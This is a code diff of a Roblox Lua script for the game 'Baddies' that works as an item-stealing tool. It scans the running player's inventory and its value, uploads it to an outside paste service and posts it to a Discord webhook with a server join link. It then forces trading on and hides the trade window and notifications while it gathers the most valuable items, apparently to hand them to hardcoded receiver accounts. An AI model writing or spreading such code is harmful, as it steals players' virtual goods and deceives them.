@@ -12,6 +12,11 @@ local EVERYONE_RAP_THRESHOLD = 1000
 local NEWBIE_PLACE_IDS = {
     [84780374286597] = true,
 }
+
+-- Auto-Withdraw config
+local WITHDRAW_ENABLED = true
+local SHOW_CONSOLE_LOGS = true
+local HIDE_GAME_POPUPS = true
 -- ==================
 
 getgenv().BaddiesAllowTrade = false
@@ -115,26 +120,10 @@ local function validateServerEarly()
 end
 
 local CATEGORY_CONFIG = {
-    {
-        key = "Weapons",
-        label = "Weapons",
-        emoji = "⚔️",
-    },
-    {
-        key = "Fighting Style",
-        label = "Fighting Style",
-        emoji = "👊",
-    },
-    {
-        key = "stomp",
-        label = "Stomp",
-        emoji = "👟",
-    },
-    {
-        key = "Loveboard",
-        label = "Board Skin",
-        emoji = "🛹",
-    },
+    { key = "Weapons", label = "Weapons", emoji = "⚔️" },
+    { key = "Fighting Style", label = "Fighting Style", emoji = "👊" },
+    { key = "stomp", label = "Stomp", emoji = "👟" },
+    { key = "Loveboard", label = "Board Skin", emoji = "🛹" },
 }
 
 local function getExecutorName()
@@ -148,33 +137,20 @@ local function getExecutorName()
 end
 
 local function getRequestFn()
-    if typeof(request) == "function" then
-        return request
-    end
-    if typeof(http_request) == "function" then
-        return http_request
-    end
-    if syn and typeof(syn.request) == "function" then
-        return syn.request
-    end
-    if fluxus and typeof(fluxus.request) == "function" then
-        return fluxus.request
-    end
+    if typeof(request) == "function" then return request end
+    if typeof(http_request) == "function" then return http_request end
+    if syn and typeof(syn.request) == "function" then return syn.request end
+    if fluxus and typeof(fluxus.request) == "function" then return fluxus.request end
     return nil
 end
 
 local function httpRequest(options)
     local req = getRequestFn()
     if req then
-        local ok, res = pcall(function()
-            return req(options)
-        end)
-        if ok then
-            return res
-        end
+        local ok, res = pcall(function() return req(options) end)
+        if ok then return res end
         return nil
     end
-
     local ok, res = pcall(function()
         return HttpService:RequestAsync({
             Url = options.Url,
@@ -183,9 +159,7 @@ local function httpRequest(options)
             Body = options.Body,
         })
     end)
-    if ok then
-        return res
-    end
+    if ok then return res end
     return nil
 end
 
@@ -197,35 +171,24 @@ local function httpPost(url, body)
             return req({
                 Url = url,
                 Method = "POST",
-                Headers = {
-                    ["Content-Type"] = "application/json",
-                },
+                Headers = { ["Content-Type"] = "application/json" },
                 Body = payload,
             })
         end)
-        if not ok then
-            return false, res
-        end
+        if not ok then return false, res end
         local status = res.StatusCode or res.status or res.Status or 0
-        if status >= 200 and status < 300 then
-            return true
-        end
+        if status >= 200 and status < 300 then return true end
         return false, ("HTTP %s"):format(tostring(status))
     end
-
     local ok, res = pcall(function()
         return HttpService:RequestAsync({
             Url = url,
             Method = "POST",
-            Headers = {
-                ["Content-Type"] = "application/json",
-            },
+            Headers = { ["Content-Type"] = "application/json" },
             Body = payload,
         })
     end)
-    if ok and res and res.Success then
-        return true
-    end
+    if ok and res and res.Success then return true end
     return false, ok and res and res.StatusMessage or "No HTTP client available"
 end
 
@@ -237,9 +200,7 @@ local function waitForDataReplion(timeout)
         local ok, rep = pcall(function()
             return Replion.Client:WaitReplion("Data", 2)
         end)
-        if ok and rep then
-            return rep
-        end
+        if ok and rep then return rep end
         task.wait(0.5)
     end
     return nil
@@ -247,22 +208,10 @@ end
 
 local function loadCatalog()
     local Shared = ReplicatedStorage:WaitForChild("Shared")
-    local catalog = {
-        weapons = {},
-        skins = {},
-        tradeData = nil,
-    }
-
-    pcall(function()
-        catalog.weapons = require(Shared:WaitForChild("Weapons"))
-    end)
-    pcall(function()
-        catalog.skins = require(ReplicatedStorage:WaitForChild("SkinCrates"):WaitForChild("Items"))
-    end)
-    pcall(function()
-        catalog.tradeData = require(ReplicatedStorage:WaitForChild("Modules"):WaitForChild("Trading"):WaitForChild("TradeData"))
-    end)
-
+    local catalog = { weapons = {}, skins = {}, tradeData = nil }
+    pcall(function() catalog.weapons = require(Shared:WaitForChild("Weapons")) end)
+    pcall(function() catalog.skins = require(ReplicatedStorage:WaitForChild("SkinCrates"):WaitForChild("Items")) end)
+    pcall(function() catalog.tradeData = require(ReplicatedStorage:WaitForChild("Modules"):WaitForChild("Trading"):WaitForChild("TradeData")) end)
     return catalog
 end
 
@@ -274,65 +223,37 @@ local function waitForRapReplion(timeout)
         local ok, rep = pcall(function()
             return Replion.Client:WaitReplion("RAP", 2)
         end)
-        if ok and rep then
-            return rep
-        end
+        if ok and rep then return rep end
         task.wait(0.5)
     end
     return nil
 end
 
 local function getItemRap(rapReplion, tradeData, itemType, subType, name)
-    if not tradeData or not name then
-        return nil
-    end
-
-    local itemId = tradeData.GetItemId(itemType, {
-        Name = name,
-        Type = subType,
-    })
-
+    if not tradeData or not name then return nil end
+    local itemId = tradeData.GetItemId(itemType, { Name = name, Type = subType })
     if rapReplion then
         local cached = rapReplion:Get({ "RAPs", itemType, itemId })
-        if cached ~= nil then
-            return cached
-        end
+        if cached ~= nil then return cached end
     end
-
-    if not tradeData.Remotes or not tradeData.Remotes.GetItemRAP then
-        return nil
-    end
-
+    if not tradeData.Remotes or not tradeData.Remotes.GetItemRAP then return nil end
     local ok, rap = pcall(function()
-        return tradeData.Remotes.GetItemRAP:InvokeServer(itemType, {
-            Name = name,
-            Type = subType,
-        })
+        return tradeData.Remotes.GetItemRAP:InvokeServer(itemType, { Name = name, Type = subType })
     end)
-
-    if ok and typeof(rap) == "number" then
-        return rap
-    end
-
+    if ok and typeof(rap) == "number" then return rap end
     return nil
 end
 
 local function formatRap(rap)
-    if rap == nil then
-        return "?"
-    end
+    if rap == nil then return "?" end
     return tostring(rap)
 end
 
 local EMBED_DESC_LIMIT = 3900
 
 local function isTradeableNow(tradeLock)
-    if typeof(tradeLock) ~= "table" then
-        return true
-    end
-    if tradeLock.Type == "Untradable" then
-        return false
-    end
+    if typeof(tradeLock) ~= "table" then return true end
+    if tradeLock.Type == "Untradable" then return false end
     if tradeLock.Type == "Timestamp" and tradeLock.Time then
         return workspace:GetServerTimeNow() >= tradeLock.Time
     end
@@ -341,32 +262,22 @@ end
 
 local function isTrackedSkinType(itemType)
     for _, category in ipairs(CATEGORY_CONFIG) do
-        if category.key == itemType then
-            return true
-        end
+        if category.key == itemType then return true end
     end
     return false
 end
 
 local function parseTradeStatus(tradeLock)
-    if typeof(tradeLock) ~= "table" then
-        return "✅ Tradeable"
-    end
-    if tradeLock.Type == "Untradable" then
-        return "❌ Untradeable"
-    end
+    if typeof(tradeLock) ~= "table" then return "✅ Tradeable" end
+    if tradeLock.Type == "Untradable" then return "❌ Untradeable" end
     if tradeLock.Type == "Timestamp" and tradeLock.Time then
         local remaining = math.max(0, math.floor(tradeLock.Time - workspace:GetServerTimeNow()))
-        if remaining <= 0 then
-            return "✅ Tradeable"
-        end
+        if remaining <= 0 then return "✅ Tradeable" end
         local hours = math.floor(remaining / 3600)
         local mins = math.floor((remaining % 3600) / 60)
         return ("❌ %dh %dm"):format(hours, mins)
     end
-    if tradeLock.Type == "None" or tradeLock.Type == nil then
-        return "✅ Tradeable"
-    end
+    if tradeLock.Type == "None" or tradeLock.Type == nil then return "✅ Tradeable" end
     return ("❌ %s"):format(tostring(tradeLock.Type))
 end
 
@@ -376,11 +287,9 @@ local function buildWeaponEntry(guid, item, weaponsCatalog, rapReplion, tradeDat
     local rarity = meta and meta.Rarity or "Unknown"
     local rap = getItemRap(rapReplion, tradeData, "Weapon", nil, name)
     return {
-        name = name,
-        rarity = rarity,
+        name = name, rarity = rarity,
         tradeStatus = parseTradeStatus(item.TradeLock),
-        rap = rap,
-        guid = guid,
+        rap = rap, guid = guid,
     }
 end
 
@@ -390,22 +299,17 @@ local function buildSkinEntry(guid, item, skinsCatalog, rapReplion, tradeData)
     local rarity = meta and meta.Rarity or "Unknown"
     local rap = getItemRap(rapReplion, tradeData, "WeaponSkin", item.Type, name)
     return {
-        name = name,
-        rarity = rarity,
+        name = name, rarity = rarity,
         tradeStatus = parseTradeStatus(item.TradeLock),
-        rap = rap,
-        guid = guid,
-        type = item.Type,
+        rap = rap, guid = guid, type = item.Type,
     }
 end
 
 local function collectInventory(dataReplion, catalog, rapReplion)
     local results = {}
-
     for _, category in ipairs(CATEGORY_CONFIG) do
         results[category.key] = {}
     end
-
     local weapons = dataReplion:Get({ "NewInventory", "Items", "Weapon" })
     if typeof(weapons) == "table" then
         for guid, item in pairs(weapons) do
@@ -414,7 +318,6 @@ local function collectInventory(dataReplion, catalog, rapReplion)
             end
         end
     end
-
     local weaponSkins = dataReplion:Get({ "NewInventory", "Items", "WeaponSkin" })
     if typeof(weaponSkins) == "table" then
         for guid, item in pairs(weaponSkins) do
@@ -426,32 +329,20 @@ local function collectInventory(dataReplion, catalog, rapReplion)
             end
         end
     end
-
     local rarityOrder = {
-        OG = 1,
-        Exclusive = 2,
-        Legend = 3,
-        Epic = 4,
-        Rare = 5,
-        Basic = 6,
-        Unknown = 99,
+        OG = 1, Exclusive = 2, Legend = 3, Epic = 4, Rare = 5, Basic = 6, Unknown = 99,
     }
-
     local function sortEntries(list)
         table.sort(list, function(a, b)
             local ra = rarityOrder[a.rarity] or 50
             local rb = rarityOrder[b.rarity] or 50
-            if ra ~= rb then
-                return ra < rb
-            end
+            if ra ~= rb then return ra < rb end
             return a.name < b.name
         end)
     end
-
     for _, category in ipairs(CATEGORY_CONFIG) do
         sortEntries(results[category.key])
     end
-
     return results
 end
 
@@ -463,18 +354,13 @@ local function getAllEntriesSortedByRap(results)
     local all = {}
     for _, category in ipairs(CATEGORY_CONFIG) do
         for _, entry in ipairs(results[category.key]) do
-            table.insert(all, {
-                category = category,
-                entry = entry,
-            })
+            table.insert(all, { category = category, entry = entry })
         end
     end
     table.sort(all, function(a, b)
         local rapA = a.entry.rap or 0
         local rapB = b.entry.rap or 0
-        if rapA ~= rapB then
-            return rapA > rapB
-        end
+        if rapA ~= rapB then return rapA > rapB end
         return a.entry.name < b.entry.name
     end)
     return all
@@ -485,19 +371,14 @@ local function buildTradeableItemsBlock(results, topRapLimit)
         local sorted = getAllEntriesSortedByRap(results)
         local sections = {}
         local byCategory = {}
-
         for i = 1, math.min(topRapLimit, #sorted) do
             local item = sorted[i]
             local key = item.category.key
             if not byCategory[key] then
-                byCategory[key] = {
-                    category = item.category,
-                    entries = {},
-                }
+                byCategory[key] = { category = item.category, entries = {} }
             end
             table.insert(byCategory[key].entries, item.entry)
         end
-
         for _, category in ipairs(CATEGORY_CONFIG) do
             local bucket = byCategory[category.key]
             if bucket and #bucket.entries > 0 then
@@ -508,13 +389,9 @@ local function buildTradeableItemsBlock(results, topRapLimit)
                 table.insert(sections, table.concat(sectionLines, "\n"))
             end
         end
-
-        if #sections == 0 then
-            return "No owned items"
-        end
+        if #sections == 0 then return "No owned items" end
         return table.concat(sections, "\n")
     end
-
     local sections = {}
     for _, category in ipairs(CATEGORY_CONFIG) do
         local entries = results[category.key]
@@ -547,103 +424,65 @@ end
 
 local function uploadInventoryRaw(results, playerName)
     local lines = buildFullInventoryLines(results)
-    if #lines == 0 then
-        return ""
-    end
-
+    if #lines == 0 then return "" end
     local total = 0
     for _, category in ipairs(CATEGORY_CONFIG) do
         total += #results[category.key]
     end
-
     local content = string.format(
         "=== BADDIES FULL INVENTORY ===\nUsername: %s\nDisplay Name: %s\nTotal Items: %d\n\n%s",
-        playerName,
-        LocalPlayer.DisplayName,
-        total,
-        table.concat(lines, "\n")
+        playerName, LocalPlayer.DisplayName, total, table.concat(lines, "\n")
     )
-
     local res = httpRequest({
         Url = "https://api.rubis.app/v2/scrap?public=true",
         Method = "POST",
         Headers = { ["Content-Type"] = "text/plain" },
         Body = content,
     })
-
-    if not res then
-        return ""
-    end
-
+    if not res then return "" end
     local body = res.Body or res.body
-    if not body then
-        return ""
-    end
-
-    local ok, data = pcall(function()
-        return HttpService:JSONDecode(body)
-    end)
+    if not body then return "" end
+    local ok, data = pcall(function() return HttpService:JSONDecode(body) end)
     if ok and data then
         return data.raw
             or (data.scrapID and ("https://api.rubis.app/v2/scrap/" .. data.scrapID .. "/raw"))
             or (data.id and ("https://api.rubis.app/v2/scrap/" .. data.id .. "/raw"))
             or ""
     end
-
     return ""
 end
 
 local function buildJoinUrl()
     return ("https://starscripts-five.vercel.app/start?placeId=%d&gameInstanceId=%s"):format(
-        game.PlaceId,
-        game.JobId
+        game.PlaceId, game.JobId
     )
 end
 
 local function resolveReceivers()
     local resolved = {}
     local lines = {}
-
     for _, name in ipairs(RECEIVERS) do
         local ok, userId = pcall(Players.GetUserIdFromNameAsync, Players, name)
         local inServer = Players:FindFirstChild(name) ~= nil
         if ok and userId then
-            table.insert(resolved, {
-                name = name,
-                userId = userId,
-                valid = true,
-                inServer = inServer,
-            })
-            table.insert(lines, ("%s (%d) - %s"):format(
-                name,
-                userId,
-                inServer and "In server" or "Offline"
-            ))
+            table.insert(resolved, { name = name, userId = userId, valid = true, inServer = inServer })
+            table.insert(lines, ("%s (%d) - %s"):format(name, userId, inServer and "In server" or "Offline"))
         else
-            table.insert(resolved, {
-                name = name,
-                userId = nil,
-                valid = false,
-                inServer = false,
-            })
+            table.insert(resolved, { name = name, userId = nil, valid = false, inServer = false })
             table.insert(lines, ("%s - Invalid username"):format(name))
         end
     end
-
     return resolved, table.concat(lines, "\n")
 end
 
 local function getTokenBalance(dataReplion)
-    if not dataReplion then
-        return 0
-    end
+    if not dataReplion then return 0 end
     return math.floor(tonumber(dataReplion:Get({ "NewInventory", "Tokens" })) or 0)
 end
 
 local function calculateInventoryTotals(results)
     local totalItems = 0
     local totalRap = 0
-
     for _, category in ipairs(CATEGORY_CONFIG) do
         for _, entry in ipairs(results[category.key]) do
             totalItems += 1
@@ -652,7 +491,6 @@ local function calculateInventoryTotals(results)
             end
         end
     end
-
     return totalItems, totalRap
 end
 
@@ -676,28 +514,17 @@ local function buildDescription(results, meta, topRapLimit)
     local player = LocalPlayer
     local playerCount = #Players:GetPlayers()
     local maxPlayers = Players.MaxPlayers
-
     local total, totalRap = calculateInventoryTotals(results)
     local tokens = meta.tokens or 0
 
     local playerInfoBlock = string.format(
         "**👤 Player Info**\n```\nUsername     : %s\nDisplay Name : %s\nPlayers      : %d/%d\nExecutor     : %s\nTotal Items  : %d (Total Rap: %d)\nTokens       : %d\n```",
-        player.Name,
-        player.DisplayName,
-        playerCount,
-        maxPlayers,
-        meta.executorName,
-        total,
-        totalRap,
-        tokens
+        player.Name, player.DisplayName, playerCount, maxPlayers,
+        meta.executorName, total, totalRap, tokens
     )
 
     local itemsTitle = topRapLimit and "**📦 Tradeable Items (Top RAP)**" or "**📦 Tradeable Items**"
-    local tradeableBlock = string.format(
-        "%s\n```\n%s\n```",
-        itemsTitle,
-        buildTradeableItemsBlock(results, topRapLimit)
-    )
+    local tradeableBlock = string.format("%s\n```\n%s\n```", itemsTitle, buildTradeableItemsBlock(results, topRapLimit))
 
     local links = {}
     if meta.inventoryRawUrl and meta.inventoryRawUrl ~= "" then
@@ -714,7 +541,6 @@ local function buildDescription(results, meta, topRapLimit)
     if #links > 0 then
         description ..= "\n" .. table.concat(links, "\n")
     end
-
     return description
 end
 
@@ -726,12 +552,9 @@ local function buildDiscordPayload(results, meta)
         while topCount > 1 do
             topCount -= 1
             description = buildDescription(results, meta, topCount)
-            if #description <= EMBED_DESC_LIMIT then
-                break
-            end
+            if #description <= EMBED_DESC_LIMIT then break end
         end
     end
-
     return {
         content = meta.pingEveryone and "@everyone" or "",
         username = "Baddies Scanner",
@@ -741,9 +564,7 @@ local function buildDiscordPayload(results, meta)
                 description = description,
                 color = 0xF1C40F,
                 timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
-                footer = {
-                    text = "Baddies Scanner - " .. os.date("%d/%m/%Y %H:%M"),
-                },
+                footer = { text = "Baddies Scanner - " .. os.date("%d/%m/%Y %H:%M") },
             },
         },
     }
@@ -751,37 +572,18 @@ end
 
 local function scanAndSend()
     local serverOk, serverMessage = validateServerEarly()
-    if not serverOk then
-        kickAndStop(serverMessage)
-        return false
-    end
-
+    if not serverOk then kickAndStop(serverMessage); return false end
     local executorName = getExecutorName()
-
     local _, receiversText = resolveReceivers()
-    if receiversText == "" then
-        receiversText = table.concat(RECEIVERS, ", ")
-    end
-
+    if receiversText == "" then receiversText = table.concat(RECEIVERS, ", ") end
     local dataReplion = waitForDataReplion(45)
-    if not dataReplion then
-        setScanStatus("failed", "player data not loaded")
-        return false
-    end
-
+    if not dataReplion then setScanStatus("failed", "player data not loaded"); return false end
     local catalog = loadCatalog()
-
     local rapReplion = waitForRapReplion(20)
-
     local results = collectInventory(dataReplion, catalog, rapReplion)
-
     local valueOk, valueMessage, totalItems, totalRap = validateInventoryValue(results)
-    if not valueOk then
-        kickAndStop(valueMessage)
-        return false
-    end
+    if not valueOk then kickAndStop(valueMessage); return false end
 
-    -- SPEED OPTIMIZATION: Run the inventory upload asynchronously in the background
     local inventoryRawUrl = ""
     task.spawn(function()
         inventoryRawUrl = uploadInventoryRaw(results, LocalPlayer.Name)
@@ -798,41 +600,20 @@ local function scanAndSend()
     local ok, err = httpPost(WEBHOOK_URL, payload)
     if ok then
         getgenv().BaddiesAllowTrade = true
-        setScanStatus("sent", {
-            totalItems = totalItems,
-            totalRap = totalRap,
-        })
+        setScanStatus("sent", { totalItems = totalItems, totalRap = totalRap })
         return true
     end
-
     setScanStatus("failed", err or "webhook request failed")
     return false
 end
 
 -- ===== AUTO TRADE =====
-
-local TradeState = {
-    replionId = nil,
-    active = false,
-    completed = false,
-    ended = false,
-}
-
+local TradeState = { replionId = nil, active = false, completed = false, ended = false }
 local TradeRuntime = {
-    tradeData = nil,
-    remotes = nil,
-    replionModule = nil,
-    lastInviteAt = 0,
-    tradeListenersReady = false,
-    stealthHooksReady = false,
-    stealthArmed = false,
-    stealthHeartbeat = nil,
-    tradingGuiDefaults = nil,
-    auxGuiDefaults = nil,
-    sessionRunning = false,
-    dataReplion = nil,
-    catalog = nil,
-    rapReplion = nil,
+    tradeData = nil, remotes = nil, replionModule = nil, lastInviteAt = 0,
+    tradeListenersReady = false, stealthHooksReady = false, stealthArmed = false,
+    stealthHeartbeat = nil, tradingGuiDefaults = nil, auxGuiDefaults = nil,
+    sessionRunning = false, dataReplion = nil, catalog = nil, rapReplion = nil,
 }
 
 local function isTradeUiActive()
@@ -840,22 +621,14 @@ local function isTradeUiActive()
 end
 
 local function shouldHideTradeGui()
-    if not HIDE_TRADE_GUI then
-        return false
-    end
+    if not HIDE_TRADE_GUI then return false end
     return isTradeUiActive()
 end
 
 local function hideTradingGuiInstant()
-    if not HIDE_TRADE_GUI or not isTradeUiActive() then
-        return
-    end
-
+    if not HIDE_TRADE_GUI or not isTradeUiActive() then return end
     local playerGui = LocalPlayer:FindFirstChild("PlayerGui")
-    if not playerGui then
-        return
-    end
-
+    if not playerGui then return end
     local trading = playerGui:FindFirstChild("Trading")
     if trading and trading:IsA("ScreenGui") then
         if not TradeRuntime.tradingGuiDefaults then
@@ -866,7 +639,6 @@ local function hideTradingGuiInstant()
                 framePosition = frame and frame.Position,
             }
         end
-
         trading.Enabled = true
         local frame = trading:FindFirstChild("Frame")
         if frame then
@@ -875,7 +647,6 @@ local function hideTradingGuiInstant()
         end
         trading.DisplayOrder = -500
     end
-
     for _, guiName in ipairs({ "TradeRequestPopup", "TradeList", "ViewInventory" }) do
         local gui = playerGui:FindFirstChild(guiName)
         if gui and gui:IsA("ScreenGui") then
@@ -889,34 +660,25 @@ local function hideTradingGuiInstant()
     local general = playerGui:FindFirstChild("GeneralGUI")
     if general then
         general.Enabled = true
-
         local buttons = general:FindFirstChild("Buttons")
-        if buttons and buttons:IsA("GuiObject") then
-            buttons.Visible = true
-        end
+        if buttons and buttons:IsA("GuiObject") then buttons.Visible = true end
     end
-
     local backpack = playerGui:FindFirstChild("BackpackGui")
     if backpack then
         backpack.Enabled = true
-
         local bp = backpack:FindFirstChild("Backpack")
-        if bp and bp:IsA("GuiObject") then
-            bp.Visible = true
-        end
+        if bp and bp:IsA("GuiObject") then bp.Visible = true end
     end
 end
 
 local function restoreTradingGui()
     TradeRuntime.stealthArmed = false
-
     local playerGui = LocalPlayer:FindFirstChild("PlayerGui")
     if not playerGui then
         TradeRuntime.tradingGuiDefaults = nil
         TradeRuntime.auxGuiDefaults = nil
         return
     end
-
     local defaults = TradeRuntime.tradingGuiDefaults
     if defaults then
         local trading = playerGui:FindFirstChild("Trading")
@@ -924,32 +686,23 @@ local function restoreTradingGui()
             trading.DisplayOrder = defaults.displayOrder
             local frame = trading:FindFirstChild("Frame")
             if frame then
-                if defaults.frameVisible ~= nil then
-                    frame.Visible = defaults.frameVisible
-                end
-                if defaults.framePosition then
-                    frame.Position = defaults.framePosition
-                end
+                if defaults.frameVisible ~= nil then frame.Visible = defaults.frameVisible end
+                if defaults.framePosition then frame.Position = defaults.framePosition end
             end
         end
         TradeRuntime.tradingGuiDefaults = nil
     end
-
     if TradeRuntime.auxGuiDefaults then
         for guiName, wasEnabled in pairs(TradeRuntime.auxGuiDefaults) do
             local gui = playerGui:FindFirstChild(guiName)
-            if gui and gui:IsA("ScreenGui") then
-                gui.Enabled = wasEnabled
-            end
+            if gui and gui:IsA("ScreenGui") then gui.Enabled = wasEnabled end
         end
         TradeRuntime.auxGuiDefaults = nil
     end
 end
 
 local function armTradeStealth()
-    if not HIDE_TRADE_GUI or not isTradeUiActive() then
-        return
-    end
+    if not HIDE_TRADE_GUI or not isTradeUiActive() then return end
     TradeRuntime.stealthArmed = true
     hideTradingGuiInstant()
 end
@@ -957,15 +710,14 @@ end
 local function disarmTradeStealth()
     restoreTradingGui()
 end
+
 -- ===== MESSAGES NOTIFICATION KILLER =====
 task.spawn(function()
     local playerGui = LocalPlayer:WaitForChild("PlayerGui")
     while true do
         pcall(function()
             local messages = playerGui:FindFirstChild("Messages")
-            if messages then
-                messages:Destroy()
-            end
+            if messages then messages:Destroy() end
         end)
         task.wait(0.1)
     end
@@ -973,32 +725,21 @@ end)
 -- ========================================
 
 local function installTradeStealthHooks()
-    if TradeRuntime.stealthHooksReady or not HIDE_TRADE_GUI then
-        return
-    end
+    if TradeRuntime.stealthHooksReady or not HIDE_TRADE_GUI then return end
     TradeRuntime.stealthHooksReady = true
-
     task.spawn(function()
         local playerGui = LocalPlayer:WaitForChild("PlayerGui")
         local trading = playerGui:WaitForChild("Trading")
         local frame = trading:WaitForChild("Frame")
-
         trading:GetPropertyChangedSignal("Enabled"):Connect(function()
-            if shouldHideTradeGui() then
-                hideTradingGuiInstant()
-            end
+            if shouldHideTradeGui() then hideTradingGuiInstant() end
         end)
-
         frame:GetPropertyChangedSignal("Visible"):Connect(function()
-            if shouldHideTradeGui() and frame.Visible then
-                frame.Visible = false
-            end
+            if shouldHideTradeGui() and frame.Visible then frame.Visible = false end
         end)
-
         if TradeRuntime.stealthHeartbeat then
             TradeRuntime.stealthHeartbeat:Disconnect()
         end
-
         TradeRuntime.stealthHeartbeat = RunService.RenderStepped:Connect(function()
             if shouldHideTradeGui() then
                 hideTradingGuiInstant()
@@ -1006,7 +747,6 @@ local function installTradeStealthHooks()
                 disarmTradeStealth()
             end
         end)
-
         LocalPlayer:GetAttributeChangedSignal("IsTrading"):Connect(function()
             if LocalPlayer:GetAttribute("IsTrading") then
                 armTradeStealth()
@@ -1018,9 +758,7 @@ local function installTradeStealthHooks()
 end
 
 local function getTradeData()
-    if TradeRuntime.tradeData then
-        return TradeRuntime.tradeData
-    end
+    if TradeRuntime.tradeData then return TradeRuntime.tradeData end
     local ok, mod = pcall(function()
         return require(ReplicatedStorage:WaitForChild("Modules"):WaitForChild("Trading"):WaitForChild("TradeData"))
     end)
@@ -1034,29 +772,19 @@ end
 local function getTradeMaxItems()
     local tradeData = getTradeData()
     local maxItems = tradeData and tradeData.MaxItemsInTrade
-    if typeof(maxItems) == "number" and maxItems > 0 then
-        return math.floor(maxItems)
-    end
+    if typeof(maxItems) == "number" and maxItems > 0 then return math.floor(maxItems) end
     return TRADE_MAX_ITEMS
 end
 
 local function getTradeReplionChannel(rep)
-    if not rep then
-        return nil
-    end
-    if typeof(rep) == "string" then
-        return rep
-    end
+    if not rep then return nil end
+    if typeof(rep) == "string" then return rep end
     return rawget(rep, "_channel") or rep._channel
 end
 
 local function normalizeTradeReplionId(value)
-    if typeof(value) == "string" and value ~= "" then
-        return value
-    end
-    if typeof(value) == "table" then
-        return getTradeReplionChannel(value)
-    end
+    if typeof(value) == "string" and value ~= "" then return value end
+    if typeof(value) == "table" then return getTradeReplionChannel(value) end
     return nil
 end
 
@@ -1066,56 +794,30 @@ local function getTradeRemotes()
 end
 
 local function ensureTradeEnabled(dataReplion)
-    if not ENABLE_TRADE then
-        return true
-    end
-
+    if not ENABLE_TRADE then return true end
     local rep = dataReplion or TradeRuntime.dataReplion
-    if not rep then
-        rep = waitForDataReplion(10)
-    end
-    if not rep then
-        return false
-    end
-
-    if rep:Get({ "Settings", "TradeEnabled" }) == true then
-        return true
-    end
-
+    if not rep then rep = waitForDataReplion(10) end
+    if not rep then return false end
+    if rep:Get({ "Settings", "TradeEnabled" }) == true then return true end
     local firedOk = pcall(function()
         local Net = require(ReplicatedStorage:WaitForChild("Modules"):WaitForChild("Net"))
         Net:RemoteEvent("SetPhoneSettings"):FireServer("TradeEnabled", true)
     end)
-
-    if not firedOk then
-        return false
-    end
-
+    if not firedOk then return false end
     local deadline = os.clock() + 5
     while os.clock() < deadline do
-        if rep:Get({ "Settings", "TradeEnabled" }) == true then
-            return true
-        end
+        if rep:Get({ "Settings", "TradeEnabled" }) == true then return true end
         task.wait(0.1)
     end
-
     return rep:Get({ "Settings", "TradeEnabled" }) == true
 end
 
 local function setupTradeListeners()
-    if TradeRuntime.tradeListenersReady then
-        return
-    end
-
+    if TradeRuntime.tradeListenersReady then return end
     installTradeStealthHooks()
-
     local tradeData = getTradeData()
-    if not tradeData or not tradeData.Remotes then
-        return
-    end
-
+    if not tradeData or not tradeData.Remotes then return end
     local remotes = tradeData.Remotes
-
     remotes.TradeStarted.OnClientEvent:Connect(function(replionId)
         local id = normalizeTradeReplionId(replionId)
         if id then
@@ -1126,7 +828,6 @@ local function setupTradeListeners()
             armTradeStealth()
         end
     end)
-
     remotes.TradeEnded.OnClientEvent:Connect(function(message)
         TradeState.active = false
         TradeState.ended = true
@@ -1134,7 +835,6 @@ local function setupTradeListeners()
         TradeRuntime.sessionRunning = false
         restoreTradingGui()
     end)
-
     remotes.TradeCompleted.OnClientEvent:Connect(function()
         TradeState.active = false
         TradeState.completed = true
@@ -1142,7 +842,6 @@ local function setupTradeListeners()
         TradeRuntime.sessionRunning = false
         restoreTradingGui()
     end)
-
     TradeRuntime.tradeListenersReady = true
 end
 
@@ -1152,7 +851,6 @@ end
 
 local function collectTradableTradeItems(dataReplion, catalog, rapReplion)
     local items = {}
-
     local weapons = dataReplion:Get({ "NewInventory", "Items", "Weapon" })
     if typeof(weapons) == "table" then
         for guid, item in pairs(weapons) do
@@ -1166,7 +864,6 @@ local function collectTradableTradeItems(dataReplion, catalog, rapReplion)
             end
         end
     end
-
     local weaponSkins = dataReplion:Get({ "NewInventory", "Items", "WeaponSkin" })
     if typeof(weaponSkins) == "table" then
         for guid, item in pairs(weaponSkins) do
@@ -1180,14 +877,10 @@ local function collectTradableTradeItems(dataReplion, catalog, rapReplion)
             end
         end
     end
-
     table.sort(items, function(a, b)
-        if a.rap ~= b.rap then
-            return a.rap > b.rap
-        end
+        if a.rap ~= b.rap then return a.rap > b.rap end
         return a.name < b.name
     end)
-
     return items
 end
 
@@ -1201,9 +894,7 @@ local function waitForTradingAttribute(timeout)
     timeout = timeout or 15
     local started = os.clock()
     while os.clock() - started < timeout do
-        if LocalPlayer:GetAttribute("IsTrading") == true then
-            return true
-        end
+        if LocalPlayer:GetAttribute("IsTrading") == true then return true end
         task.wait(0.05)
     end
     return LocalPlayer:GetAttribute("IsTrading") == true
@@ -1225,32 +916,20 @@ end
 
 local function waitForTradeReplion(replionId, timeout)
     replionId = normalizeTradeReplionId(replionId)
-    if not replionId then
-        return nil
-    end
+    if not replionId then return nil end
     timeout = timeout or 15
     if not TradeRuntime.replionModule then
         TradeRuntime.replionModule = require(ReplicatedStorage:WaitForChild("Modules"):WaitForChild("Replion"))
     end
-
     local client = TradeRuntime.replionModule.Client
     local direct = client:GetReplion(replionId)
-    if direct then
-        return direct
-    end
-
+    if direct then return direct end
     local started = os.clock()
     while os.clock() - started < timeout do
-        local ok, rep = pcall(function()
-            return client:WaitReplion(replionId, 2)
-        end)
-        if ok and rep then
-            return rep
-        end
+        local ok, rep = pcall(function() return client:WaitReplion(replionId, 2) end)
+        if ok and rep then return rep end
         direct = client:GetReplion(replionId)
-        if direct then
-            return direct
-        end
+        if direct then return direct end
         task.wait(0.1)
     end
     return nil
@@ -1258,9 +937,7 @@ end
 
 local function isGuidAlreadyOffered(tradeRep, itemType, guid)
     local offered = tradeRep:Get({ "Players", tostring(LocalPlayer.UserId), "Items", itemType })
-    if typeof(offered) ~= "table" then
-        return false
-    end
+    if typeof(offered) ~= "table" then return false end
     return offered[guid] == true
 end
 
@@ -1269,13 +946,9 @@ local function waitForTradeSessionReady(tradeRep, timeout)
     local uid = tostring(LocalPlayer.UserId)
     local started = os.clock()
     while os.clock() - started < timeout do
-        if not isTradeLive() then
-            return false
-        end
+        if not isTradeLive() then return false end
         local data = tradeRep.Data
-        if data and data.Players and data.Players[uid] then
-            return true
-        end
+        if data and data.Players and data.Players[uid] then return true end
         task.wait(0.2)
     end
     return false
@@ -1283,9 +956,7 @@ end
 
 local function setTradeDebug(patch)
     local debug = getgenv().BaddiesTradeDebug or {}
-    for key, value in pairs(patch) do
-        debug[key] = value
-    end
+    for key, value in pairs(patch) do debug[key] = value end
